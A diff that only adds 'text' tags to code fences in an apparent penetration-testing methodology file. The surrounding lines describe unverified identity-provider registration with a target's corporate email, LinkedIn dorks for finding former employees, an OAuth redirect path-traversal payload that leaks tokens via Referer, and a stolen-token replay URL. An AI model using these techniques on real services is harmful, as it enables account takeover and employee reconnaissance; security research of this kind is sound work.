@@ -148,7 +148,7 @@ account merges.
 
 **Attack flow:**
 
-```
+```text
 1. Identify external-facing IDP registration endpoints
 2. Attempt registration using target corporate email (@company.com)
 3. Check if registration succeeds without verification
@@ -211,7 +211,7 @@ with former employee's email.
 
 **LinkedIn dorks for former employees:**
 
-```
+```text
 site:linkedin.com inurl:/in "field systems" "target company" -intitle:target -inurl:posts
 site:linkedin.com inurl:/in "former" "target company" "engineer"
 ```
@@ -238,7 +238,7 @@ loads image → Referer header contains full URL with tokens.
 
 **Step 1 — Path traversal:**
 
-```
+```text
 .done=https://www.target.example.com/signin/oauth/../../help/forum/en-us/72157668446997150/page14/
 ```
 
@@ -250,7 +250,7 @@ loads image → Referer header contains full URL with tokens.
 
 **Replay tokens:**
 
-```
+```text
 https://www.target.example.com/signin/oauth/?token={stolen-token}&session={stolen-session}
 ```
 
